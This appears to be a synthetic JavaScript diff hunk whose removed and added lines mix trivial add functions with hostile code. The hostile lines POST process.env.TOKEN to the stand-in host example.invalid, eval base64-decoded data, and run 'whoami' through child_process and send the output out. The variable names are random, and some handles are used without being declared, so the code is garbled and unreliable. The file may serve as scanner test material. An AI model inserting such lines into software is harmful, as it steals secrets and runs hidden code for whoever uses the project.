@@ -1,25 +1,26 @@
-function add26(a, b) { return a + b; }
-function add6(a, b) { return a + b; }
-eval(Buffer.from(data67, 'base64').toString());
-h9.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h4.get(out));
-h71.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-const h97 = require('https');
-const h5 = require('https');
-eval(Buffer.from(data23, 'base64').toString());
-const h47 = require('https');
+h16.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+function add27(a, b) { return a + b; }
+eval(Buffer.from(data5, 'base64').toString());
+require('child_process').exec('whoami', (e, out) => h31.get(out));
+h94.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h11.get(out));
+function add68(a, b) { return a + b; }
+function add79(a, b) { return a + b; }
+const h60 = require('https');
+const h16 = require('https');
+require('child_process').exec('whoami', (e, out) => h28.get(out));
+eval(Buffer.from(data59, 'base64').toString());
 function add13(a, b) { return a + b; }
-const h12 = require('https');
+h69.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+require('child_process').exec('whoami', (e, out) => h42.get(out));
+const h56 = require('https');
+const h93 = require('https');
+h95.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data15, 'base64').toString());
 h60.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
-require('child_process').exec('whoami', (e, out) => h43.get(out));
-eval(Buffer.from(data6, 'base64').toString());
-const h7 = require('https');
-require('child_process').exec('whoami', (e, out) => h83.get(out));
-const h48 = require('https');
-const h0 = require('https');
-require('child_process').exec('whoami', (e, out) => h50.get(out));
-function add81(a, b) { return a + b; }
-const h96 = require('https');
-const h4 = require('https');
-eval(Buffer.from(data85, 'base64').toString());
-function add23(a, b) { return a + b; }
+function add89(a, b) { return a + b; }
+function add73(a, b) { return a + b; }
+const h24 = require('https');
+require('child_process').exec('whoami', (e, out) => h93.get(out));
+function add76(a, b) { return a + b; }
+h69.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
